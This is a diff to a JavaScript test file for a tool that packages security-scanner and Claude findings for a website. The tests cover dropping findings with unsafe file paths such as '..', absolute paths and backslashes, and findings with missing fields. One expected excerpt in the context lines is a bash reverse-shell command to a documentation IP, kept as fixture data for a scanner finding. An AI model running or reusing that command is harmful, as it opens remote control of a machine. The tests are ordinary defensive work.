@@ -120,3 +120,27 @@ test("what the site would refuse is never built: lone surrogates, a Claude findi
   const { findings } = payloadOf([scanner({ detail: "a\ud800b" }), scanner({ detail: "", line: 4 })], [claude({ line: null }), claude({ line: 2, quote: "x\udc00y" })]);
   assert.deepEqual(findings.map((f) => [f.kind, f.detail, f.excerpt]).sort(), [["claude", null, "x?y"], ["scanner", "a?b", "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1"]]);
 });
+
+test("a finding whose file the site would refuse is dropped and the others are kept", () => {
+  const bad = ["hooks/run\\x.sh", `${"a/".repeat(600)}x.sh`, "a//b", "./a", "a/../b", "/abs.sh", ""];
+  const sent = payloadOf([...bad.map((file) => scanner({ file })), scanner({ file: "ok.sh" })], bad.map((path) => claude({ path })));
+  assert.deepEqual(sent.findings.map((f) => f.file), ["ok.sh"]);
+});
+
+test("a subfolder from a target address is normalised, and one with .. offers nothing", () => {
+  assert.equal(payloadOf([scanner()], [], new Map(), { subpath: "a//./b/" }).findings[0].file, "a/b/hooks/run.sh");
+  assert.deepEqual(payloadOf([scanner()], [claude()], new Map(), { subpath: "a/../b" }).findings, []);
+});
+
+test("a finding missing its detail, file or quote is dropped, never sent as the text undefined", () => {
+  const sent = payloadOf(
+    [scanner({ detail: undefined }), scanner({ detail: "" }), scanner({ file: undefined }), scanner({ line: 4 })],
+    [claude({ path: undefined }), claude({ quote: undefined }), claude({ line: 2 })],
+  );
+  assert.deepEqual(sent.findings.map((f) => [f.kind, f.line]), [["scanner", 4], ["claude", 2]]);
+  assert.ok(!JSON.stringify(sent).includes("undefined"));
+});
+
+test("fitPayload offers nothing when there are no findings", () => {
+  assert.equal(fitPayload(payloadOf([])), null);
+});
